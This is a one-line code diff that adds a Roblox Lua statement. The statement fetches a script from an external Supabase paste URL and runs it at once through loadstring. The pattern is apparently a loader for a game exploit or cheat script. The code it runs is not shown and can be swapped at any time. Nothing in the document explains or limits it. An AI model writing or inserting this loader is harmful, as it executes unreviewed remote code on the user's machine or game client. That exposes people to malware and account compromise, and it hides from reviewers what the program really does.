@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://msuelcjkfclhrnwuywte.supabase.co/functions/v1/get-paste?id=0d9ae021-c4c4-4872-8ebb-46f09006a1f3"))()
